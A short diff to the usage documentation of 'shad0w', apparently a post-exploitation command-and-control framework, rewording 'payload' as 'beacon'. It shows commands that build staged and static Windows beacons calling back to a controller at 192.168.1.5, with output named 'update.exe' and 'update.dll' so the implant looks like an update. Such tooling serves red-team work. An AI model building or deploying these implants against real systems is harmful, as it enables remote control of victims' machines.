@@ -160,7 +160,7 @@ To compile the beacon in debug mode, use the -d flag.
 
 ### Example
 
-Generate a secure staged payload in EXE format.
+Generate a secure staged beacon in EXE format.
 
 ```
 shad0w beacon -p x64/windows/secure -H 192.168.1.5 -f exe -o update.exe
@@ -171,10 +171,10 @@ It has been tested on:
     x64 Windows Server 2019
 It may work on other systems as well.
 
-[+] Created beacon.exe (340992 bytes)
+[+] Created update.exe (340992 bytes)
 ```
 
-Generate a secure static payload in DLL format.
+Generate a secure static beacon in DLL format.
 
 ```
 └─# shad0w beacon -p x64/windows/secure/static -H 192.168.1.5 -f dll -o update.dll
